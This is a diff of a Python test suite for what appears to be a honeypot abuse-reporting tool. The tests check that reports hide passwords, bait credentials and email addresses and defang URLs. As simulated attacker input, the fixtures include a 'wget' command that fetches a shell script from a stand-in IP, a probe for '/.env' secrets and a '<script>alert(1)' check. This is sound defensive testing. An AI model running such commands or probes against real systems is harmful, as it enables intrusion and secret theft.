@@ -32,7 +32,7 @@ class Report(Mem):
                          cow("cowrie.command.input", t + 2, input="wget http://198.51.100.9/x.sh\nHello fake@victim.org " + bait)],
                         [can(t + 3, 21, 40001, {"USERNAME": "ftpuser", "PASSWORD": "Secret-pw-2"}),
                          can(t + 4, 80, 40002, {"PATH": "/.env?h=203.0.113.250", "HP_REPLY": "env"})])
-        self.assertIn(IP + ":51234  ssh  command: wget hxxp://198.51.100.9/x.sh\\x0aHello ***@victim.org [hidden]", out)
+        self.assertIn(IP + ":51234  ssh  command: wget hxxp://198.51.100.9/x.sh\\x0aHello [mail] [hidden]", out)
         self.assertIn(IP + ":40001  ftp  login attempt, user=ftpuser password=[hidden]", out)
         self.assertIn(":40002  http  GET /.env?h=[self]\n", out)
         for hidden in ("Secret-pw", bait, "http://", "[reply", "203.0.113.250", "Target address"):
@@ -48,7 +48,33 @@ class Report(Mem):
         t = int(time.time()) - 600
         z = datetime.fromtimestamp(t, timezone.utc).strftime("%Y-%m-%dT%H:%M:%S.000Z")
         out = self.load(tail=["%s CLOSE host=%s port=45555 fd=5 time=100.000 bytes=10" % (z, IP)])
-        self.assertIn(datetime.fromtimestamp(t - 100, timezone.utc).strftime("%Y-%m-%d %H:%M:%S") + "  " + IP + ":45555  ssh  connection held", out)
+        self.assertIn(datetime.fromtimestamp(t, timezone.utc).strftime("%Y-%m-%d %H:%M:%S") + "  " + IP + ":45555  ssh  connection closed, held for 100 s", out)
+
+    def test_codex_120_hidden_values(self):
+        t, bait = time.time() - 600, BAIT["mysql_backup"]
+        for i, b in enumerate(("bob / Secret / pw", " / Secret / pw", "relay: x / Secret", '{"a / Secret', "GET x / Secret")):
+            self.assertNotIn("Secret", app.rep_canary("ftp", b), i)
+        self.assertNotIn("Secret", app.rep_canary("redis", json.dumps({"ARGS": "Secret", "CMD": "AUTH"})))
+        self.assertEqual(app.rep_canary("http", "POST /login?user=a&password=Secret (200)  body: pw=Secret  \u00b7 Mozilla"), "POST /login?user=a&password=[hidden] (200)")
+        enc = "".join("%%%02x" % ord(c) for c in bait)
+        for v in (bait.upper(), enc, enc.upper(), "x " + bait[:12] + "…", "cat " + bait[:9]):
+            out = app.rep_text(v)
+            self.assertIn("[hidden]", out)
+            self.assertNotIn(bait[:6].lower(), out.lower())
+        self.assertEqual(app.rep_text("VICTIM.example"), "[self]")
+        self.assertEqual(app.rep_text("ftp://a.b/x mailto:örjan@ex.org HTTPS://c.d"), "ftp[:]//a.b/x mailto[:][mail] hxxpS://c.d")
+
+    def test_codex_120_evidence(self):
+        t = time.time() - 600
+        self.assertIsNone(self.load(canary=[can(t, 1161, 9, {"REQUESTS": ["1.3"]})]))          # SNMP on another port
+        self.assertIn("scanned", self.load(canary=[can(t, 80, 5, {"PATH": "/", "USERAGENT": "x login attempt, user"})]))
+        # two addresses with one session id: the port belongs to its own address
+        app.store(self.con, [("p1", t, "45.10.20.60", "cowrie", "connect", "dup", "ssh", "22"), ("p2", t, IP, "cowrie", "connect", "dup", "ssh", "22"),
+                             ("p3", t + 1, IP, "cowrie", "cmd", "dup", "id", None)])
+        app.store_sports(self.con, [(1111, "p1"), (2222, "p2")])
+        self.assertIn(IP + ":2222  ssh  command: id", app.abuse_report(self.con, IP))
+        long = ([], [(1.0, "å" * 900)], ["x"])
+        self.assertLessEqual(len(app.report_mailto("a@example.net", IP, long)), app.REPORT_MAILTO)
 
     def test_a_scan_is_not_called_an_attack(self):
         t = time.time() - 60
@@ -91,7 +117,7 @@ class Web(SettingsKey):
         self.assertNotIn("<script>alert(1)", str(body))
         href = str(body).split('href="mailto:')[1].split('"')[0]
         self.assertTrue(href.startswith("abuse@example.net?"))
-        self.assertLess(len(href), app.REPORT_MAILTO + 300)
+        self.assertLess(len(href), app.REPORT_MAILTO + 100)
         r, body = self.get("/ip/%s/report.txt" % IP)
         self.assertIn("abusix.com/contactdb", str(body))
         self.assertEqual((r.status, r.getheader("Content-Type")), (200, "text/plain; charset=utf-8"))
